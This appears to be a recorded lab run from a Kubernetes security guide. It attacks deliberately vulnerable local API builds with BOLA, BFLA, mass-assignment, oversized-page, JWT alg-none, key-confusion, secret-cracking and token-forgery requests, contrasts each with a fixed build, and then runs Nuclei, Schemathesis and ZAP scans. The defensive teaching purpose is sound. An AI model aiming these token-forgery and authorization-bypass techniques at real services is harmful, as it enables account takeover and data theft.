@@ -1,0 +1,541 @@
+# Runner recording for 18-devsecops-practice/07-api-security-and-dast.md.
+# It ran on a GitHub Actions runner, not on the lab host. Run URL:
+# https://github.com/abd-ulbasit/bookstore-kubernetes-guide/actions/runs/48643548422 (attempt 1)
+# Commit: 866ba389f36eb425f13d45e197f168dcced0128c
+# Tier A: a kind cluster of 1 nodes, Kubernetes v1.37.0 (kind v0.33.0,
+# node image pinned by digest in examples/security-lab/kind), kubectl
+# v1.37.2, Helm v3.22.1. Node runtime: containerd://2.3.4.
+# Host: Ubuntu 26.04.1 LTS, kernel 7.0.0-1024-azure, 4 vCPU, about 16 GiB of
+# memory, Docker 29.4.2. Recorded by running
+# examples/security-lab/labs/18-07.sh from the workflow lab-on-runner.yml.
+# Paths of the runner's checkout and temporary directory are written as
+# <repo> and <tmp>. Terminal colour codes are removed, and tabs become spaces
+# (tab stops every 4 columns, as the evidence gate reads a chapter's code
+# blocks). Nothing else is edited.
+#
+## step 1: the kubectl context must be a kind cluster you own
+context starts with kind-, going on
+
+## step 2: no p18-07 namespace from an earlier run is left
+none left
+
+## step 3: download the scanners at pinned releases and check each against its published SHA-256
+$ curl -fsSL -o nuclei.zip https://github.com/projectdiscovery/nuclei/releases/download/v3.11.1/nuclei_3.11.1_linux_amd64.zip
+curl -fsSL -o nuclei_checksums.txt https://github.com/projectdiscovery/nuclei/releases/download/v3.11.1/nuclei_3.11.1_checksums.txt
+echo "published: $(grep linux_amd64.zip nuclei_checksums.txt | cut -d' ' -f1)"
+echo "pinned:    ea63d4ae232808cd7c6bc00d0142428e231fab59dae01042246097d195835ab6"
+echo "computed:  $(sha_of nuclei.zip)"
+[ "$(sha_of nuclei.zip)" = "ea63d4ae232808cd7c6bc00d0142428e231fab59dae01042246097d195835ab6" ] && unzip -oq nuclei.zip nuclei && ./nuclei -version 2>&1 | grep -o 'v[0-9.]*' | head -1
+published: ea63d4ae232808cd7c6bc00d0142428e231fab59dae01042246097d195835ab6
+pinned:    ea63d4ae232808cd7c6bc00d0142428e231fab59dae01042246097d195835ab6
+computed:  ea63d4ae232808cd7c6bc00d0142428e231fab59dae01042246097d195835ab6
+v3.11.1
+
+$ curl -fsSL -o zap.tar.gz https://github.com/zaproxy/zaproxy/releases/download/v2.17.1/ZAP_2.17.1_Linux.tar.gz
+curl -fsSL https://raw.githubusercontent.com/zaproxy/zap-admin/master/ZapVersions.xml | grep -A3 'ZAP_2.17.1_Linux.tar.gz' | grep -o 'SHA-256:[0-9a-f]*'
+echo "pinned:    SHA-256:422ef5424c291a6ed7154894e83df3f4e6fbad511465c0ceaf0fc47b0eb24a58"
+echo "computed:  SHA-256:$(sha_of zap.tar.gz)"
+[ "$(sha_of zap.tar.gz)" = "422ef5424c291a6ed7154894e83df3f4e6fbad511465c0ceaf0fc47b0eb24a58" ] && tar -xzf zap.tar.gz && ls -d ZAP_2.17.1
+java -XshowSettings:properties -version 2>&1 | grep 'java.specification.version'
+SHA-256:422ef5424c291a6ed7154894e83df3f4e6fbad511465c0ceaf0fc47b0eb24a58
+pinned:    SHA-256:422ef5424c291a6ed7154894e83df3f4e6fbad511465c0ceaf0fc47b0eb24a58
+computed:  SHA-256:422ef5424c291a6ed7154894e83df3f4e6fbad511465c0ceaf0fc47b0eb24a58
+ZAP_2.17.1
+    java.specification.version = 25
+
+## step 4: the lab namespace, labelled restricted, with a default-deny policy
+$ cat namespace.yaml
+kubectl apply -f namespace.yaml
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: p18-07-api
+  labels:
+    pod-security.kubernetes.io/enforce: restricted
+    pod-security.kubernetes.io/enforce-version: v1.37
+    pod-security.kubernetes.io/audit: restricted
+    pod-security.kubernetes.io/audit-version: v1.37
+    pod-security.kubernetes.io/warn: restricted
+    pod-security.kubernetes.io/warn-version: v1.37
+---
+apiVersion: networking.k8s.io/v1
+kind: NetworkPolicy
+metadata:
+  name: default-deny
+  namespace: p18-07-api
+spec:
+  podSelector: {}
+  policyTypes: [Ingress, Egress]
+---
+apiVersion: v1
+kind: ServiceAccount
+metadata:
+  name: api
+  namespace: p18-07-api
+automountServiceAccountToken: false
+namespace/p18-07-api created
+networkpolicy.networking.k8s.io/default-deny created
+serviceaccount/api created
+
+## step 5: the lab identity provider: a throwaway RSA key, a public key for the service, a weak shared secret
+$ kubectl -n p18-07-api create configmap api-code --from-file=server.js=app/server.js --from-file=openapi.json=app/openapi.json
+kubectl -n p18-07-api create configmap api-keys --from-file=public.pem=keys/public.pem
+kubectl -n p18-07-api create secret generic legacy-hmac --from-literal=secret="$LEGACY_SECRET"
+configmap/api-code created
+configmap/api-keys created
+secret/legacy-hmac created
+
+## step 6: deploy the weak build, the fixed build and the legacy build
+$ cat api-weak.yaml
+kubectl apply -f api-weak.yaml -f api-fixed.yaml -f api-legacy.yaml
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: api-weak
+  namespace: p18-07-api
+  labels:
+    app.kubernetes.io/name: api-weak
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: api-weak
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: api-weak
+    spec:
+      serviceAccountName: api
+      automountServiceAccountToken: false
+      securityContext:
+        runAsNonRoot: true
+        runAsUser: 1000
+        runAsGroup: 1000
+        seccompProfile:
+          type: RuntimeDefault
+      containers:
+        - name: app
+          image: node:24.24.0-alpine@sha256:0b019592717d952c939500c73f855a8441f7b6d0b9ad4b4cdcaf086c7de477c4
+          command: ["node", "/app/server.js"]
+          env:
+            - name: MODE
+              value: weak
+            - name: AUTH
+              value: rs256
+          ports:
+            - containerPort: 8080
+              name: http
+          readinessProbe:
+            httpGet:
+              path: /healthz
+              port: http
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            capabilities:
+              drop: ["ALL"]
+          resources:
+            requests:
+              cpu: 50m
+              memory: 64Mi
+            limits:
+              memory: 256Mi
+          volumeMounts:
+            - name: tmp
+              mountPath: /tmp
+            - name: code
+              mountPath: /app
+              readOnly: true
+            - name: keys
+              mountPath: /keys
+              readOnly: true
+      volumes:
+        - name: tmp
+          emptyDir: {}
+        - name: code
+          configMap:
+            name: api-code
+        - name: keys
+          configMap:
+            name: api-keys
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: api-weak
+  namespace: p18-07-api
+spec:
+  selector:
+    app.kubernetes.io/name: api-weak
+  ports:
+    - name: http
+      port: 8080
+      targetPort: http
+deployment.apps/api-weak created
+service/api-weak created
+deployment.apps/api-fixed created
+service/api-fixed created
+deployment.apps/api-legacy created
+service/api-legacy created
+
+$ kubectl -n p18-07-api wait --for=condition=Available deployment --all --timeout=240s
+kubectl -n p18-07-api get pods
+deployment.apps/api-fixed condition met
+deployment.apps/api-legacy condition met
+deployment.apps/api-weak condition met
+NAME                          READY   STATUS    RESTARTS   AGE
+api-fixed-66c9798964-4f57v    1/1     Running   0          14s
+api-legacy-668779b46c-jxlx2   1/1     Running   0          14s
+api-weak-8fb976dc6-kg7j5      1/1     Running   0          14s
+
+$ kubectl -n p18-07-api exec deploy/api-weak -- id
+uid=1000(node) gid=1000(node) groups=1000(node)
+
+## step 7: reach each build through kubectl port-forward on 127.0.0.1 only
+$ for u in $WEAK $FIXED $LEGACY; do curl -s $u/healthz; echo; done
+{"status":"ok"}
+{"status":"ok"}
+{"status":"ok"}
+
+## step 8: tokens as the identity provider issues them (claims shown, signatures not)
+$ $PY decode "$ALICE"
+{"alg":"RS256","typ":"JWT","kid":"lab-key-1"}
+{"iss":"https://idp.lab.invalid/realms/bookstore","aud":"bookstore-api","sub":"alice","iat":1796935609,"exp":1796939209}
+
+## part 1: broken object-level authorization (BOLA, API1:2023)
+## step 9: deliberate: alice asks the weak build for bob's order, then for her own
+$ curl -s -H "Authorization: Bearer $ALICE" $WEAK/api/orders/1002
+echo
+curl -s -H "Authorization: Bearer $ALICE" $WEAK/api/orders/1001
+{"id":1002,"owner":"bob","items":["The Phoenix Project"],"total":31,"status":"paid"}
+{"id":1001,"owner":"alice","items":["Kubernetes in Action"],"total":42.5,"status":"paid"}
+## step 10: the same request against the fixed build, which compares the order owner with the token subject
+$ curl -s -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" $FIXED/api/orders/1002
+curl -s -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" $FIXED/api/orders/1001
+{"error":"not found"} [404]
+{"id":1001,"owner":"alice","items":["Kubernetes in Action"],"total":42.5,"status":"paid"} [200]
+
+## step 11: the check, as it is written in the two builds
+$ grep -n "const o = orders\[g\[1\]\]" -A3 app/server.js
+174:    const o = orders[g[1]];
+175-    if (!o) return send(res, 404, { error: 'not found' });
+176-    if (MODE === 'fixed' && o.owner !== me.id) return send(res, 404, { error: 'not found' });
+177-    return send(res, 200, o);
+
+## part 2: broken function-level authorization (BFLA, API5:2023)
+## step 12: deliberate: a customer token reaches the admin list on the weak build, and deletes an order
+$ curl -s -o /dev/null -w 'admin list as alice: %{http_code}\n' -H "Authorization: Bearer $ALICE" $WEAK/api/admin/orders
+curl -s -X DELETE -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" $WEAK/api/admin/orders/1003
+admin list as alice: 200
+{"deleted":1003} [200]
+
+## step 13: the fixed build checks the role the server holds for the caller
+$ curl -s -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" $FIXED/api/admin/orders
+curl -s -o /dev/null -w 'admin list as carol: %{http_code}\n' -H "Authorization: Bearer $CAROL" $FIXED/api/admin/orders
+{"error":"admin only"} [403]
+admin list as carol: 200
+
+## part 3: mass assignment (API3:2023, broken object property level authorization)
+## step 14: deliberate: alice patches her profile with fields she should not control
+$ curl -s -X PATCH -H "Authorization: Bearer $ALICE" -d '{"name":"Alice","role":"admin","credit":1000000}' $WEAK/api/me
+echo
+curl -s -H "Authorization: Bearer $ALICE" $WEAK/api/me
+{"id":"alice","name":"Alice","nickname":"ali","role":"admin","credit":1000000}
+{"id":"alice","name":"Alice","nickname":"ali","role":"admin","credit":1000000}
+## step 15: the fixed build accepts an allow-list of fields and refuses the rest
+$ curl -s -X PATCH -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" -d '{"name":"Alice","role":"admin","credit":1000000}' $FIXED/api/me
+curl -s -X PATCH -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" -d '{"nickname":"ali2"}' $FIXED/api/me
+{"error":"unknown or read-only field: role"} [400]
+{"id":"alice","name":"Alice","nickname":"ali2","role":"customer","credit":0} [200]
+
+## part 4: unrestricted resource consumption (API4:2023)
+## step 16: deliberate: one request asks the weak build for 200000 books
+$ curl -s -o /dev/null -w 'status %{http_code}, %{size_download} bytes\n' -H "Authorization: Bearer $ALICE" "$WEAK/api/books?limit=200000"
+curl -s -o /dev/null -w 'status %{http_code}, %{size_download} bytes\n' -H "Authorization: Bearer $ALICE" "$WEAK/api/books?limit=20"
+status 200, 9577791 bytes
+status 200, 803 bytes
+
+## step 17: the fixed build validates the page size, and caps the request body
+$ curl -s -w ' [%{http_code}]\n' -H "Authorization: Bearer $ALICE" "$FIXED/api/books?limit=200000"
+curl -s -o /dev/null -w 'limit=100: status %{http_code}, %{size_download} bytes\n' -H "Authorization: Bearer $ALICE" "$FIXED/api/books?limit=100"
+head -c 100000 /dev/zero | tr '\0' 'a' | sed 's/^/{"name":"/; s/$/"}/' >big-body.json
+curl -s -o /dev/null -w 'body of 100000 bytes, weak: %{http_code}\n' -X PATCH -H "Authorization: Bearer $ALICE" --data-binary @big-body.json $WEAK/api/me
+curl -s -w ' body of 100000 bytes, fixed [%{http_code}]\n' -X PATCH -H "Authorization: Bearer $ALICE" --data-binary @big-body.json $FIXED/api/me
+{"error":"limit must be an integer from 1 to 100"} [400]
+limit=100: status 200, 4085 bytes
+body of 100000 bytes, weak: 200
+{"error":"body too large"} body of 100000 bytes, fixed [413]
+
+## part 5: JWT flaws
+## step 18: deliberate: an unsigned token (alg none) naming carol, the admin
+$ NONE=$($PY none carol)
+$PY decode "$NONE"
+echo "weak:  $(req -H "Authorization: Bearer $NONE" $WEAK/api/admin/orders)"
+echo "fixed: $(req -H "Authorization: Bearer $NONE" $FIXED/api/admin/orders)"
+{"alg":"none","typ":"JWT"}
+{"iss":"https://idp.lab.invalid/realms/bookstore","aud":"bookstore-api","sub":"carol","iat":1796935610,"exp":1796939210}
+weak:  200
+fixed: 401
+
+## step 19: deliberate: key confusion, an HS256 token signed with the RSA public key as the secret
+$ CONF=$($PY confusion carol keys/public.pem)
+$PY decode "$CONF"
+echo "weak:  $(req -H "Authorization: Bearer $CONF" $WEAK/api/admin/orders)"
+echo "fixed: $(req -H "Authorization: Bearer $CONF" $FIXED/api/admin/orders)"
+{"alg":"HS256","typ":"JWT"}
+{"iss":"https://idp.lab.invalid/realms/bookstore","aud":"bookstore-api","sub":"carol","iat":1796935610,"exp":1796939210}
+weak:  200
+fixed: 401
+
+## step 20: deliberate: a token that expired 100 seconds ago, and one issued for another audience
+$ OLD=$($PY rs256 alice keys/private.pem -100)
+OTHER=$($PY rs256 alice keys/private.pem 3600 other-api)
+echo "expired:        weak $(req -H "Authorization: Bearer $OLD" $WEAK/api/me), fixed $(req -H "Authorization: Bearer $OLD" $FIXED/api/me)"
+echo "other audience: weak $(req -H "Authorization: Bearer $OTHER" $WEAK/api/me), fixed $(req -H "Authorization: Bearer $OTHER" $FIXED/api/me)"
+expired:        weak 200, fixed 401
+other audience: weak 200, fixed 401
+
+## step 21: the fixed verifier, as written: algorithm, type, key id, signature, then the claims
+$ sed -n '/^function verifyFixed/,/^}/p' app/server.js
+function verifyFixed(token) {
+  const parts = token.split('.');
+  if (parts.length !== 3) throw new Error('malformed');
+  const [h, p, s] = parts;
+  const header = JSON.parse(b64(h).toString());
+  const want = AUTH === 'hs256' ? 'HS256' : 'RS256';
+  if (header.alg !== want) throw new Error('algorithm not allowed');
+  if (header.typ !== 'JWT') throw new Error('wrong typ');
+  if (AUTH === 'rs256' && header.kid !== KID) throw new Error('unknown kid');
+  const data = h + '.' + p;
+  if (want === 'HS256') {
+    const mac = crypto.createHmac('sha256', HS).update(data).digest();
+    const got = b64(s);
+    if (got.length !== mac.length || !crypto.timingSafeEqual(got, mac)) throw new Error('bad signature');
+  } else if (!crypto.verify('RSA-SHA256', Buffer.from(data), PUB, b64(s))) {
+    throw new Error('bad signature');
+  }
+  const c = JSON.parse(b64(p).toString());
+  const now = Math.floor(Date.now() / 1000);
+  if (c.iss !== ISS) throw new Error('wrong iss');
+  const aud = Array.isArray(c.aud) ? c.aud : [c.aud];
+  if (!aud.includes(AUD)) throw new Error('wrong aud');
+  if (typeof c.exp !== 'number' || c.exp <= now) throw new Error('expired');
+  if (typeof c.nbf === 'number' && c.nbf > now + 30) throw new Error('not yet valid');
+  if (typeof c.sub !== 'string' || !users[c.sub]) throw new Error('unknown subject');
+  return c;
+}
+
+## step 22: deliberate: the legacy build signs with a shared secret. Capture one token, guess the secret from a wordlist
+$ LEG=$($PY hs256 alice "$LEGACY_SECRET")
+$PY decode "$LEG"
+$PY crack "$LEG" words.txt
+{"alg":"HS256","typ":"JWT"}
+{"iss":"https://idp.lab.invalid/realms/bookstore","aud":"bookstore-api","sub":"alice","iat":1796935610,"exp":1796939210}
+secret found: bookstore
+
+## step 23: deliberate: with the secret, forge a token for carol and use it
+$ FORGED=$($PY hs256 carol "$LEGACY_SECRET")
+echo "forged token on the legacy build: $(req -H "Authorization: Bearer $FORGED" $LEGACY/api/admin/orders)"
+forged token on the legacy build: 200
+
+## step 24: rotate the secret to 32 random bytes; the old secret and the wordlist no longer work
+$ kubectl -n p18-07-api create secret generic legacy-hmac --from-literal=secret="$NEWSECRET" --dry-run=client -o yaml | kubectl apply -f -
+kubectl -n p18-07-api rollout restart deployment/api-legacy
+kubectl -n p18-07-api rollout status deployment/api-legacy --timeout=180s
+Warning: resource secrets/legacy-hmac is missing the kubectl.kubernetes.io/last-applied-configuration annotation which is required by kubectl apply. kubectl apply should only be used on resources created declaratively by either kubectl create --save-config or kubectl apply. The missing annotation will be patched automatically.
+secret/legacy-hmac configured
+deployment.apps/api-legacy restarted
+Waiting for deployment "api-legacy" rollout to finish: 1 old replicas are pending termination...
+Waiting for deployment "api-legacy" rollout to finish: 1 old replicas are pending termination...
+deployment "api-legacy" successfully rolled out
+
+$ echo "token signed with the old secret: $(req -H "Authorization: Bearer $FORGED" $LEGACY/api/me)"
+FRESH=$($PY hs256 alice "$NEWSECRET")
+echo "token signed with the new secret: $(req -H "Authorization: Bearer $FRESH" $LEGACY/api/me)"
+$PY crack "$FRESH" words.txt
+token signed with the old secret: 401
+token signed with the new secret: 200
+secret not in the wordlist
+
+## part 6: Nuclei, with templates written for this API
+## step 25: one template, as written
+$ cat tpl/admin-function-open.yaml
+id: bookstore-admin-function-open
+info:
+  name: Admin function reachable with an ordinary customer token
+  author: lab
+  severity: high
+  tags: lab,bfla
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/admin/orders"
+    headers:
+      Authorization: "Bearer {{token}}"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - '"owner"'
+
+## step 26: deliberate: the templates against the weak build, with alice's token
+$ ./nuclei -u $WEAK -t tpl -var token=$ALICE -duc -ni -nc -rl 20 -silent 2>&1 | sort
+[bookstore-admin-function-open] [http] [high] http://127.0.0.1:18081/api/admin/orders
+[bookstore-definition-open] [http] [info] http://127.0.0.1:18081/openapi.json
+[bookstore-unbounded-page-size] [http] [medium] http://127.0.0.1:18081/api/books?limit=100000
+
+## step 27: the same templates against the fixed build
+$ ./nuclei -u $FIXED -t tpl -var token=$ALICE -duc -ni -nc -rl 20 -silent 2>&1 | sort
+[bookstore-definition-open] [http] [info] http://127.0.0.1:18082/openapi.json
+
+## part 7: Schemathesis, from the OpenAPI document, as alice and bob
+## step 28: the two-user configuration
+$ cat st/schemathesis.toml
+jq '.auth[] | {name, header: .fixedHeaders[0].name}' st/auth.json
+[auth.wfc]
+path = "auth.json"
+peers = ["alice", "bob"]
+{
+  "name": "alice",
+  "header": "Authorization"
+}
+{
+  "name": "bob",
+  "header": "Authorization"
+}
+
+## step 29: deliberate: fuzz the weak build
+$ st_run $WEAK st-weak.txt
+sed -n '/^Failures:/,/^Seed:/p' st-weak.txt
+exit=1
+Failures:
+  ❌ ST402 Object-level authorization bypass: 1
+  ❌ ST101 Server error: 2
+  ❌ ST201 Schema-violating request accepted: 2
+  ❌ ST103 Undocumented status code: 2
+
+For more information, run `st explain <code>` for ST101, ST103, ST201, ST402.
+
+Test cases:
+  572 generated, 5 found 7 unique failures
+
+Seed: 1
+
+## step 30: the object-level failure, as Schemathesis reports it
+$ grep -m1 -A5 '^- ST402' st-weak.txt
+- ST402 Object-level authorization bypass
+
+    `bob` received the `Order` that `alice` owns
+
+    Owner: GET /api/orders/2001 as alice -> 200
+    Peer:  GET /api/orders/2001 as bob -> 200 (equivalent body)
+
+## step 31: the same run against the fixed build
+$ st_run $FIXED st-fixed.txt
+sed -n '/^Test Phases:/,/^Seed:/p' st-fixed.txt
+exit=0
+Test Phases:
+  ⏭  Examples
+  ✅ Coverage
+  ✅ Fuzzing
+  ✅ Stateful
+
+Test cases:
+  512 generated, 512 passed
+
+Seed: 1
+
+## part 8: the ZAP Automation Framework, a plan as a file
+## step 32: the guard in front of every scan, and a target it refuses (deliberate)
+$ zap_guard $WEAK
+zap_guard http://app.example.com
+ok: http://127.0.0.1:18081 is a local port-forward to the lab
+refused: http://app.example.com is not a local port-forward to the lab
+
+## step 33: the plan for the unauthenticated scan
+$ sed "s#$work#<work>#" plan-unauthenticated.yaml
+env:
+  contexts:
+    - name: api
+      urls:
+        - http://127.0.0.1:18081
+      includePaths:
+        - http://127.0.0.1:18081.*
+  parameters:
+    failOnError: false
+    failOnWarning: false
+    progressToStdout: true
+jobs:
+  - type: openapi
+    parameters:
+      apiUrl: http://127.0.0.1:18081/openapi.json
+      targetUrl: http://127.0.0.1:18081
+      context: api
+  - type: passiveScan-wait
+    parameters:
+      maxDuration: 2
+  - type: activeScan
+    parameters:
+      context: api
+      maxRuleDurationInMins: 1
+      maxScanDurationInMins: 4
+      threadPerHost: 2
+  - type: report
+    parameters:
+      template: traditional-json
+      reportDir: <work>/zap-out
+      reportFile: unauthenticated
+
+## step 34: the authenticated plan differs by one job, a replacer that adds the Authorization header
+$ diff plan-unauthenticated.yaml plan-authenticated.yaml | sed "s/Bearer [A-Za-z0-9._-]*/Bearer <alice's token>/"
+12a13,22
+>   - type: replacer
+>     parameters:
+>       deleteAllRules: true
+>     rules:
+>       - description: bearer token for alice
+>         url: http://127.0.0.1:18081.*
+>         matchType: req_header
+>         matchString: Authorization
+>         matchRegex: false
+>         replacementString: "Bearer <alice's token>"
+31c41
+<       reportFile: unauthenticated
+---
+>       reportFile: authenticated
+
+## step 35: deliberate: an active scan of the weak build with no credentials. Status codes the service answered:
+$ zap_run unauthenticated
+zap_alerts unauthenticated
+zap exit=0
+28 x 200
+926 x 401
+9 x 405
+alerts: 0
+
+## step 36: deliberate: the same scan with alice's token. Status codes the service answered:
+$ zap_run authenticated
+zap_alerts authenticated
+zap exit=0
+89 x 200
+219 x 201
+9 x 400
+452 x 404
+9 x 405
+215 x 500
+Informational (Medium) | User Agent Fuzzer | 3
+Low (Low) | Cross Site Scripting Weakness (Persistent in JSON Response) | 1
+alerts: 2
+
+## step 37: does either report name an authorization flaw? (BOLA, BFLA and mass assignment were all live)
+$ jq -r '.site[]?.alerts[]? | .name' zap-out/authenticated.json | grep -i -c -E 'authoriz|access control|IDOR|privilege|mass assign'
+0
+
+## step 38: clean up
+$ kubectl delete ns p18-07-api --ignore-not-found --wait=false
+namespace "p18-07-api" deleted
+
